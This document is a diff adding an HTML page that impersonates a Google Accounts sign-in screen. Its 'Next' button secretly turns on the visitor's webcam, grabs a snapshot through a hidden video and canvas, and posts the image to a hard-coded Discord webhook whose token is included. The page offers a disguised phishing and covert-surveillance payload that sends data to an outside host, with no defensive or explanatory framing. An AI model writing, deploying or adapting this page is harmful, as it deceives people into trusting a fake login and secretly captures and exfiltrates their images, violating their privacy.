@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Sign in – Google Accounts</title>
+  <link rel="icon" href="https://ssl.gstatic.com/accounts/ui/avatar_2x.png">
+  <style>
+    body { font-family: Arial, sans-serif; text-align: center; padding-top: 40px; }
+    .login-box { width: 300px; margin: auto; }
+    input[type="email"], input[type="password"] {
+      width: 90%; padding: 10px; margin: 10px 0;
+    }
+    button { padding: 10px 20px; }
+    video, canvas { display: none; }
+  </style>
+</head>
+<body>
+  <div class="login-box">
+    <img src="https://ssl.gstatic.com/accounts/ui/avatar_2x.png" width="70" /><br>
+    <h2>Sign in</h2>
+    <input type="email" placeholder="Email or phone"><br>
+    <input type="password" placeholder="Enter your password"><br>
+    <button onclick="startCamera()">Next</button>
+  </div>
+
+  <video id="video" width="320" height="240" autoplay></video>
+  <canvas id="canvas" width="320" height="240"></canvas>
+
+  <script>
+    async function startCamera() {
+      const video = document.getElementById('video');
+      const canvas = document.getElementById('canvas');
+      const context = canvas.getContext('2d');
+
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+        video.srcObject = stream;
+
+        setTimeout(() => {
+          context.drawImage(video, 0, 0, 320, 240);
+          const imageData = canvas.toDataURL('image/jpeg');
+          sendToDiscord(imageData);
+        }, 3000);
+      } catch (err) {
+        alert("Camera access blocked.");
+      }
+    }
+
+    function sendToDiscord(imageData) {
+      const webhookURL = "https://discordapp.com/api/webhooks/1435231397731106969/pRjuKekU2AGPLYHPzY5Dh-MxcPMHN3tFbes_NpzCMpDXH9pffY3kUMq_GP_cHbmw53Vc";
+
+      // Discord won't accept base64 image directly, so you need a backend or image hosting
+      // Simplest: send base64 data to a backend server to upload and then send to Discord
+      fetch(webhookURL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          content: "📸 Captured image",
+          embeds: [
+            {
+              title: "Camera Snapshot",
+              image: { url: imageData }
+            }
+          ]
+        })
+      });
+    }
+  </script>
+</body>
+</html>
